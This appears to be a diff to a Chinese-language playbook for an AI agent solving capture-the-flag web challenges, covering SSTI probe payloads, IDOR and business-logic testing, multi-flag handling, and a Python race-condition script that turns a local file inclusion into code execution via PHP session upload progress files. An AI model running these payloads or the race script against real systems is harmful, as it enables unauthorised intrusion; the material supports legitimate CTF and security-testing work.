@@ -26,7 +26,7 @@ SSTI 探测载荷：`{{7*7}}` / `${7*7}` / `<%=7*7%>` / `#{7*7}` 定引擎（Jin
 ## 权限越界与业务逻辑（IDOR business logic）
 多角色 `http_client` `session_name` 罐（`user`/`admin` 各一）交叉重放：换 id/角色/对象引用测水平→垂直越权；业务逻辑测负数、跳步、改价改量；并发竞争用 `python_exec` AsyncClient/多线程打双花/限购/TOCTOU。每个端点登记黑板 `target`（`surface_type=http_route`，`untested→probing→exploited|dead`）。
 
-## 多 Flag 节奏（multi-flag rhythm）
+## 多 Flag 节奏（multi-flag rhythm partial flag accepted lateral）
 `PARTIAL FLAG ACCEPTED` 表示还有 Flag：子域、其他角色、管理面板、API 各自藏分；回黑板目标清单挑下一个未测节点；每发现用工具实证后才 `submit_flag`。
 
 ## 服务端 XSS 与校验 Bot 迭代绕过（XSS filter bypass bot iteration）
@@ -59,8 +59,7 @@ LFI 有包含点但无文件上传落盘路径时的补链顺序：① `php://fi
 ## LFI 会话竞争最小并发脚本骨架（session upload progress race script skeleton）
 单端点、单会话同步竞争读写，`python_exec` 运行（`save_name` 复用，`timeout` 内收敛，严禁手工单次 curl 瞎试）：
 ```python
-import threading, httpx
-BASE="http://TARGET"; SID="tihu123"; hit=threading.Event()
+import threading, httpx; BASE="http://TARGET"; SID="tihu123"; hit=threading.Event()
 def writer():
     while not hit.is_set():
         httpx.post(BASE+"/", files={"f":("x.txt",b"a")},
@@ -70,8 +69,7 @@ def reader():
     while not hit.is_set():
         r=httpx.get(f"{BASE}/?page=/tmp/sess_{SID}", cookies={"PHPSESSID":SID}, timeout=5)
         if "X_MARKER" in r.text: print(r.text); hit.set()
-ts=[threading.Thread(target=writer) for _ in range(4)]+[threading.Thread(target=reader) for _ in range(6)]
-[t.start() for t in ts]; [t.join() for t in ts]
+ts=[threading.Thread(target=writer) for _ in range(4)]+[threading.Thread(target=reader) for _ in range(6)]; [t.start() for t in ts]; [t.join() for t in ts]
 ```
 判定信号：任一响应含 `X_MARKER` 或命令输出（`uid=`/Flag 正文）即命中 → 立即 `hit.set()` 收敛并固化参数重放收 Flag；写线程 4~8 条 + 读线程 4~10 条起步，30s 无果加写线程密度或换 multipart 端点；LFI 点参数名（`page/file/path`）与 session 文件名 `/tmp/sess_<SID>` 先用 `php://filter` 读源码确认。脚本结构：写/读双线程共享 `Event` 停止，读线程命中即全局退出，防挂死。
 
